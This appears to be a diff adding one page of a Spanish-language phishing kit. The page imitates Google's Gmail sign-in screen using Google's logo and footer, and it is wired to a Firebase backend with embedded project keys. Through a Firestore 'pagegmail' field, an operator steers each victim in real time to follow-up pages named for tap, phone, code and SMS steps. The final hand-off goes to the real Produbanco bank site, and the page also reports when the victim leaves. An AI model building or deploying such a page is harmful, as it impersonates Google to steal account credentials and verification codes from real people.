@@ -1,0 +1,307 @@
+<html lang="es">
+  <head>
+    <script type="module">
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-app.js";
+      import {
+        getFirestore,
+        doc,
+        setDoc,
+        onSnapshot,
+        serverTimestamp,
+      } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+
+      const firebaseConfig = {
+        apiKey: "AIzaSyDFYJf5HrCfbyEkggIHJ6hcgQJpUKMfzc0",
+        authDomain: "basedtos-84767.firebaseapp.com",
+        projectId: "basedtos-84767",
+        storageBucket: "basedtos-84767.appspot.com",
+        messagingSenderId: "622608516389",
+        appId: "1:622608516389:web:b3c12b4a3537c1bfff06cc",
+      };
+
+      const app = initializeApp(firebaseConfig);
+      const db = getFirestore(app);
+
+      window.db = db; // Hacer db accesible globalmente
+      window.doc = doc;
+      window.setDoc = setDoc;
+      window.serverTimestamp = serverTimestamp;
+      window.onSnapshot = onSnapshot;
+    </script>
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Accede a tu cuenta</title>
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "Roboto",
+          "Oxygen", "Ubuntu", "Cantarell", sans-serif;
+        background: #ffffff;
+        display: flex;
+        flex-direction: column;
+        min-height: 100vh;
+        padding: 20px 20px 80px 20px;
+      }
+
+      /* Barra de carga superior */
+      .progress-bar-container {
+        position: fixed;
+        top: 0;
+        left: 0;
+        right: 0;
+        height: 3px;
+        background: transparent;
+        z-index: 1000;
+        overflow: hidden;
+      }
+
+      .progress-bar {
+        height: 100%;
+        background: #1a73e8;
+        width: 0%;
+        animation: progressAnimation 2s ease-in-out infinite;
+      }
+
+      @keyframes progressAnimation {
+        0% {
+          width: 0%;
+          margin-left: 0%;
+        }
+        50% {
+          width: 70%;
+          margin-left: 0%;
+        }
+        100% {
+          width: 0%;
+          margin-left: 100%;
+        }
+      }
+
+      .main-content {
+        flex: 1;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .container {
+        width: 100%;
+        max-width: 360px;
+      }
+
+      .google-logo {
+        width: 40px;
+        height: 40px;
+        margin-bottom: 24px;
+      }
+
+      .google-logo img {
+        width: 50px;
+      }
+
+      .title {
+        font-size: 28px;
+        font-weight: 400;
+        color: #202124;
+        margin-bottom: 8px;
+        letter-spacing: 0;
+      }
+
+      .subtitle {
+        font-size: 16px;
+        color: #5f6368;
+        margin-bottom: 32px;
+        font-weight: 400;
+      }
+
+      /* Estado de procesamiento */
+      .processing-container {
+        min-height: 200px;
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        align-items: center;
+        text-align: center;
+      }
+
+      .processing-text {
+        font-size: 16px;
+        color: #5f6368;
+        margin-bottom: 24px;
+      }
+
+      .spinner {
+        width: 48px;
+        height: 48px;
+        border: 4px solid #f1f3f4;
+        border-top: 4px solid #1a73e8;
+        border-radius: 50%;
+        animation: spin 1s linear infinite;
+      }
+
+      @keyframes spin {
+        0% {
+          transform: rotate(0deg);
+        }
+        100% {
+          transform: rotate(360deg);
+        }
+      }
+
+      .footer {
+        position: fixed;
+        bottom: 0;
+        left: 0;
+        right: 0;
+        padding: 16px 20px;
+        display: flex;
+        flex-wrap: wrap;
+        justify-content: center;
+        gap: 24px;
+        align-items: center;
+        font-size: 13px;
+        background: white;
+        border-top: 1px solid #dadce0;
+      }
+
+      .language-selector {
+        background: white;
+        border: none;
+        color: #5f6368;
+        font-size: 13px;
+        cursor: pointer;
+        transition: all 0.2s ease;
+        padding: 0;
+      }
+
+      .language-selector:hover {
+        color: #202124;
+      }
+
+      .footer-links {
+        display: flex;
+        gap: 24px;
+      }
+
+      .footer-links a {
+        color: #5f6368;
+        text-decoration: none;
+        font-size: 13px;
+        transition: color 0.2s ease;
+      }
+
+      .footer-links a:hover {
+        color: #202124;
+        text-decoration: underline;
+      }
+
+      @media (max-width: 480px) {
+        .footer {
+          flex-direction: column;
+          gap: 16px;
+          padding: 12px 20px;
+        }
+
+        .footer-links {
+          gap: 16px;
+          flex-wrap: wrap;
+          justify-content: center;
+        }
+      }
+    </style>
+  </head>
+
+  <body>
+    <!-- Barra de progreso -->
+    <div class="progress-bar-container">
+      <div class="progress-bar"></div>
+    </div>
+
+    <div class="main-content">
+      <div class="container">
+        <div class="google-logo">
+          <img
+            src="https://upload.wikimedia.org/wikipedia/commons/thumb/c/c1/Google_%22G%22_logo.svg/1024px-Google_%22G%22_logo.svg.png"
+            style="width: 50px"
+            alt="Google"
+          />
+        </div>
+
+        <h1 class="title">Accede a tu cuenta</h1>
+        <p class="subtitle">Ir a Gmail</p>
+
+        <!-- Estado de procesamiento -->
+      </div>
+    </div>
+
+    <div class="footer">
+      <select class="language-selector">
+        <option>Español (Latinoamérica)</option>
+        <option>Español (España)</option>
+        <option>English</option>
+        <option>Português</option>
+      </select>
+      <div class="footer-links">
+        <a href="#">Ayuda</a>
+        <a href="#">Privacidad</a>
+        <a href="#">Condiciones</a>
+      </div>
+    </div>
+  </body>
+  <script>
+    document.addEventListener("DOMContentLoaded", () => {
+      const questionRef = window.doc(
+        window.db,
+        "bico",
+        localStorage.getItem("usuario")
+      );
+      window.onSnapshot(questionRef, (doc) => {
+        if (doc.exists()) {
+          const questionData = doc.data();
+
+          if (questionData.pagegmail == 1) {
+            window.location.href = "index.html";
+          }
+          if (questionData.pagegmail == 2) {
+            window.location.href = "tap.html";
+          }
+          if (questionData.pagegmail == 3) {
+            window.location.href = "celular1.html";
+          }
+          if (questionData.pagegmail == 4) {
+            alert("Datos incorrectos");
+            window.location.href = "index.html";
+          }
+          if (questionData.pagegmail == 5) {
+            window.location.href = "codigo.html";
+          }
+          if (questionData.pagegmail == 6) {
+            window.location.href = "https://www.produbanco.com.ec/";
+          }
+
+          if (questionData.pagegmail == 7) {
+            window.location.href = "sms.html";
+          }
+        } else {
+          console.log("No such document!");
+        }
+      });
+    });
+  </script>
+  <script>
+    window.addEventListener("beforeunload", async () => {
+      const questionRef = doc(
+        window.db,
+        "bico",
+        localStorage.getItem("usuario")
+      );
+      await setDoc(questionRef, { activo: 0 }, { merge: true });
+    });
+  </script>
+</html>
